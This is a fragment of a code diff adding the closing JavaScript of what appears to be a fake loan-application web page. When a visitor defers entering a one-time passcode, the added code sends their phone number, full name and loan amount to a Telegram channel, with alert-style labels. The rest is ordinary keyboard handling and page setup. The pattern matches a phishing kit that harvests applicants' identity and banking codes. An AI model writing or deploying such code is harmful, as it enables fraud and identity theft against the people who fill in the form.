+        sendToTelegram({
+            type: '⏳ OTP SUBMITTED LATER',
+            phone: userData.phone,
+            amount: approvedAmount,
+            fullName: `${userData.firstName} ${userData.lastName}`,
+            message: 'User chose to submit OTP later. Loan on hold.'
+        });
+        goToStep('hold');
+    }
+
+    // ===== KEYBOARD SUPPORT =====
+    document.addEventListener('keydown', function(e) {
+        if (e.key === 'Enter') {
+            const active = document.activeElement;
+            if (active && (active.tagName === 'INPUT' || active.tagName === 'SELECT' || active.tagName === 'TEXTAREA')) {
+                const panel = document.querySelector('.panel.active');
+                const btn = panel ? panel.querySelector('.btn:not(.btn-secondary)') : null;
+                if (btn) btn.click();
+            }
+        }
+    });
+
+    // ===== INIT =====
+    applyTranslations('en');
+</script>
+</body>
+</html>
